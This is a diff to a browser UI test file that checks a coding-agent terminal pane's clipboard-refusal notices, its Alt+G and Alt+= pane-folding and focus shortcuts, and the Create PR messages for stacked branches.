+  assert.equal(await said.textContent(), "The browser refused the coding agent's copy, often because the drag took more than five seconds.",
+    'a refusal says so, and waits');
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => !document.querySelector('#notices > li[data-kind="clipboard"] .text')?.textContent.includes('drag'));
+  assert.equal(await said.textContent(), "The browser refused the coding agent's copy.", 'a click refused as well is not put down to a drag');
   await fresh.evaluate(() => { window.refuseClipboard = false; });
   await refusal.locator('button.act').click();
   await fresh.waitForFunction(() => window.copiedText.length > 1);
@@ -5865,7 +6852,8 @@ test('with the agent reporting the mouse, Option-drag on a Mac selects in the te
   let sock;
   const frames = [];
   const fresh = await newPage({
-    init: `Object.defineProperty(Navigator.prototype, 'platform', { get: () => 'MacIntel' }); (${stubClipboard})();`,
+    platform: 'MacIntel',
+    init: stubClipboard,
     pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
   });
   const reports = () => frames.filter((f) => f.type === 'input' && f.data.startsWith('\x1b[<')).length;
@@ -5882,7 +6870,7 @@ test('with the agent reporting the mouse, Option-drag on a Mac selects in the te
   await dragRow(fresh, ['Alt']);
   const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
   await refusal.waitFor();
-  assert.match(await refusal.textContent(), /selection was not copied/, 'a refusal waits as a notice');
+  assert.match(await refusal.textContent(), /refused to copy your selection/, 'a refusal waits as a notice');
   await fresh.evaluate(() => { window.refuseClipboard = false; });
   await dragRow(fresh, ['Alt']);
   await refusal.waitFor({ state: 'detached' });
@@ -5909,7 +6897,12 @@ test('with the mouse not reported, a plain drag in the terminal copies and a cli
   await dragRow(fresh);
   const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
   await refusal.waitFor();
-  assert.match(await refusal.textContent(), /selection was not copied/, 'a refusal says so');
+  const said = refusal.locator('.text');
+  assert.equal(await said.textContent(), 'The browser refused to copy your selection, often because the drag took more than five seconds.',
+    'a refusal says so');
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => !document.querySelector('#notices > li[data-kind="clipboard"] .text')?.textContent.includes('drag'));
+  assert.equal(await said.textContent(), 'The browser refused to copy your selection.', 'a click refused as well is not put down to a drag');
   await fresh.close();
 });
 
@@ -6154,23 +7147,137 @@ test('Alt+X waits for a tick or untick still in flight on the open file', { skip
   await fresh.close();
 });
 
-// Alt+G is the coding agent pane's ▼: from inside the terminal it folds the
-// pane and the focus lands on the ▼, from where the same key unfolds it and
-// puts the focus back. The agent never sees it.
-test('Alt+G folds the coding agent pane from the terminal and unfolds it from its ▼', { skip }, async () => {
+// Alt+G goes to the coding agent and never hides it: the first press puts the
+// focus in its terminal, and one made there folds the diff for the room, or
+// brings it back. The page's clock is held, and moved by hand, because a second
+// press within AGAIN_MS does something else (the next test) and how long a
+// press takes depends on the machine.
+const foldedPanes = (p) => p.$eval('main', (m) => ['diff', 'term', 'queue'].filter((x) => m.classList.contains(`${x}-off`)));
+const focusIn = (p, sel) => p.evaluate((s) => document.querySelector(s).contains(document.activeElement), sel);
+const passTime = (p, ms) => p.evaluate((ms) => {
+  window.clock = (window.clock ?? performance.now()) + ms;
+  performance.now = () => window.clock;   // an own property, over Performance.prototype's
+}, ms);
+test('Alt+G goes to the coding agent, and pressed there folds the diff and brings it back', { skip }, async () => {
   const { fresh, typed } = await agentPage();
-  const focused = () => fresh.evaluate(() => document.activeElement.id);
-  assert.equal(await fresh.getAttribute('#term-fold', 'title'), 'collapse the coding agent pane (Alt+G)');
+  const press = async () => { await passTime(fresh, 1000); await fresh.keyboard.press('Alt+KeyG'); };
   await fresh.locator('#term-host').click();
-  await fresh.keyboard.press('Alt+KeyG');
-  await fresh.waitForFunction(() => document.querySelector('main').classList.contains('term-off'));
-  assert.equal(await focused(), 'term-fold');
-  assert.equal(await fresh.getAttribute('#term-fold', 'title'), 'expand the coding agent pane (Alt+G)');
-  await fresh.keyboard.press('Alt+KeyG');
-  await fresh.waitForFunction(() => !document.querySelector('main').classList.contains('term-off'));
-  assert.equal(await fresh.evaluate(() => document.getElementById('term-host').contains(document.activeElement)), true);
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), [], 'with no file open there is nothing to fold');
+  await openFile(fresh);
+  assert.equal(await focusIn(fresh, '#term-host'), false);
+  await press();
+  assert.equal(await focusIn(fresh, '#term-host'), true, 'from elsewhere it goes to the terminal');
+  assert.deepEqual(await foldedPanes(fresh), [], 'and folds nothing');
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), ['diff'], 'from the terminal it folds the diff');
+  assert.equal(await focusIn(fresh, '#term-host'), true);
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), [], 'and brings it back');
+  assert.equal(await focusIn(fresh, '#term-host'), true);
+  await fresh.click('#term-fold');
+  assert.deepEqual(await foldedPanes(fresh), ['term']);
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), [], 'a folded terminal opens');
+  assert.equal(await focusIn(fresh, '#term-host'), true, 'with the focus in it');
   await settle(fresh);
-  assert.equal(typed().length, 0);
+  assert.deepEqual(typed(), [], 'the agent got none of it');
+  await fresh.close();
+});
+
+// Two presses in quick succession end with the agent enlarged wherever they
+// started, as a queue tab's key pressed twice enlarges the queue. From the
+// terminal, or with the diff folded already, plain alternation would end with
+// the diff open.
+test('Alt+G pressed twice gives the coding agent the room, wherever it starts', { skip }, async () => {
+  const { fresh } = await agentPage();
+  const twice = async () => {
+    await passTime(fresh, 1000);
+    await fresh.keyboard.press('Alt+KeyG');
+    await fresh.keyboard.press('Alt+KeyG');
+  };
+  const enlarged = async (from) => {
+    assert.deepEqual(await foldedPanes(fresh), ['diff'], from);
+    assert.equal(await focusIn(fresh, '#term-host'), true, from);
+  };
+  await openFile(fresh);
+  await twice();
+  await enlarged('from outside the terminal');
+  await openFile(fresh);
+  await fresh.locator('#term-host').click();
+  await twice();
+  await enlarged('from the terminal');
+  await fresh.locator('#diff-fold').focus();
+  await twice();
+  await enlarged('from outside it, with the diff folded already');
+  await fresh.close();
+});
+
+// Alt+= is Alt+G for the diff: to it, then the coding agent folded for the room.
+// The focus lands on the body that scrolls, so the arrows read on from there.
+// With no file open there is no diff to go to, and the agent gets the key.
+test('Alt+= goes to the diff, and pressed there folds the coding agent and brings it back', { skip }, async () => {
+  const { fresh, typed } = await agentPage();
+  const press = async () => { await passTime(fresh, 1000); await fresh.keyboard.press('Alt+Equal'); };
+  const twice = async () => { await press(); await fresh.keyboard.press('Alt+Equal'); };
+  const inDiff = () => fresh.evaluate(() => document.activeElement.id === 'diff-body');
+  await fresh.locator('#term-host').click();
+  await press();
+  for (let i = 0; !typed().length && i < 100; i++) await fresh.waitForTimeout(50);
+  assert.deepEqual(typed(), [{ type: 'input', data: '\x1b=' }], 'with no file open the agent gets it');
+  await fresh.route('**/api/diff', (r) => r.fulfill({ json: { path: 'evil.js',
+    patch: '@@ -0,0 +1,200 @@\n' + Array.from({ length: 200 }, (_, i) => `+line ${i}`).join('\n') } }));
+  await openFile(fresh);
+  await fresh.locator('#term-host').click();
+  await press();
+  assert.equal(await inDiff(), true, 'from the terminal it goes to the diff');
+  assert.deepEqual(await foldedPanes(fresh), [], 'and folds nothing');
+  await fresh.keyboard.press('ArrowDown');
+  await fresh.waitForFunction(() => document.getElementById('diff-body').scrollTop > 0);
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), ['term'], 'from the diff it folds the coding agent');
+  assert.equal(await inDiff(), true);
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), [], 'and brings it back');
+  assert.equal(await inDiff(), true, 'without taking the focus to it');
+  await fresh.click('#diff-fold');
+  await fresh.locator('#term-host').click();
+  await press();
+  assert.deepEqual(await foldedPanes(fresh), [], 'a folded diff opens');
+  assert.equal(await inDiff(), true, 'with the focus in it');
+  await fresh.locator('#term-host').click();
+  await twice();
+  assert.deepEqual(await foldedPanes(fresh), ['term'], 'twice from outside, the diff has the room');
+  await fresh.locator('#term-fold').focus();
+  await twice();
+  assert.deepEqual(await foldedPanes(fresh), ['term'], 'and with the coding agent folded already');
+  await passTime(fresh, 1000);
+  await fresh.keyboard.press('Alt+KeyG');
+  assert.deepEqual(await foldedPanes(fresh), [], 'Alt+G then opens the coding agent');
+  assert.equal(await focusIn(fresh, '#term-host'), true);
+  await settle(fresh);
+  assert.equal(typed().length, 1, 'the agent got nothing more');
+  await fresh.close();
+});
+
+// A file that leaves the pull request while it is being read after Alt+= takes
+// the diff with it, and the focus would fall to <body>, with the coding agent
+// still folded for a diff that is gone. It goes back to the agent instead.
+test('a diff closed by a poll while Alt+= has the focus in it hands the focus to the coding agent', { skip }, async () => {
+  const fresh = await newPage({ clock: true });
+  await openFile(fresh);
+  await passTime(fresh, 1000);
+  await fresh.keyboard.press('Alt+Equal');
+  await fresh.keyboard.press('Alt+Equal');
+  assert.deepEqual(await foldedPanes(fresh), ['term']);
+  assert.equal(await fresh.evaluate(() => document.activeElement.id), 'diff-body');
+  await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, pr: { ...pr, files: pr.files.filter((f) => f.path !== 'evil.js') } } }));
+  const polled = fresh.waitForResponse('**/api/status');
+  await fresh.clock.fastForward(61_000);
+  await polled;
+  await fresh.waitForFunction(() => document.getElementById('diff').hidden);
+  assert.deepEqual(await foldedPanes(fresh), [], 'the coding agent back');
+  assert.equal(await focusIn(fresh, '#term-host'), true, 'with the focus in it');
   await fresh.close();
 });
 
@@ -7353,6 +8460,22 @@ test('Create PR stays disabled through a poll while the first click is pushing',
   release();
   await p.locator('#pr-head .pr-links button.primary:not([disabled])').waitFor();
   assert.equal(asked, 1);
+  await p.close();
+});
+
+// Create PR on a branch stacked on another opens a compare page against that
+// branch (compareBase in server.js), and says so, since a compare page used
+// to be against the default branch. Against the default branch, nothing is said.
+test('Create PR says when it compares against the branch below, not the default branch', { skip }, async () => {
+  const p = await newPage({ st: { ...status, branch: 'impl', pr: null }, ready: '#pr-head .pr-branch-name' });
+  let answer = { url: 'about:blank', pushed: true, base: 'idea' };
+  await p.route('**/api/pr/create', (r) => r.fulfill({ json: answer }));
+  const button = p.locator('#pr-head .pr-links button.primary');
+  await button.click();
+  await p.locator('#toast:not([hidden])', { hasText: 'Pushed this branch to origin first. Comparing against idea, the branch this is built on.' }).waitFor();
+  answer = { url: 'about:blank', pushed: true, base: status.defaultBranch };
+  await p.locator('#pr-head .pr-links button.primary:not([disabled])').click();
+  await p.locator('#toast:not([hidden])', { hasText: /^Pushed this branch to origin first\.$/ }).waitFor();
   await p.close();
 });
 
